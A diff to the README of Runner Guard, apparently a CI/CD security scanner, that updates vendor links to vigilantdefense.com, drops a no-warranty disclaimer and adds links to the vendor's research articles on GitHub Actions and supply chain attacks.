-- **[CyberDNA](https://vigilantnow.com)**, our analysis workspace and the home of Vigilant's zero-breach guarantee. Where our analysts correlate pipeline findings, supply chain risk, and external exposure into a single forensic picture of your environment, and stand behind the outcome.
+- **[ThreatCert](https://vigilantdefense.com)** -- attack surface intelligence platform mapping full kill chains with audit-ready evidence
+- **[CyberDNA](https://vigilantdefense.com)** -- analysis workspace with Vigilant's zero-breach guarantee
 
 Vigilant donates 25% of profit to organizations combating human trafficking and supporting orphan care worldwide.
 
-For enterprise support, custom rule development, or security assessments, visit [vigilantnow.com](https://vigilantnow.com).
-
----
-
-## Disclaimer
-
-Runner Guard is provided as-is with no warranty. Use at your own risk. This tool identifies potential vulnerabilities but does not guarantee complete coverage. It is not a substitute for a professional security assessment.
+For enterprise support, custom rule development, or security assessments, visit [vigilantdefense.com](https://vigilantdefense.com). Read the research that informs Runner Guard's detection rules in our [CI/CD vulnerability scan of the top 50,000 GitHub repositories](https://www.vigilantdefense.com/research/github-top-50k-repos-cicd-security-scan) and the companion deep dives: [Supply Chain Crisis: Unpinned GitHub Actions](https://www.vigilantdefense.com/research/supply-chain-crisis-unpinned-github-actions), [CI/CD Chain Attack Anatomy](https://www.vigilantdefense.com/research/cicd-chain-attack-anatomy-recon-to-exfiltration), and [From Scanner to Weapon: the LiteLLM Supply Chain Attack](https://www.vigilantdefense.com/research/from-scanner-to-weapon-inside-the-supply-chain-attack-that-backdoored-the-1-ai-key-management-library).
 
 ---
 
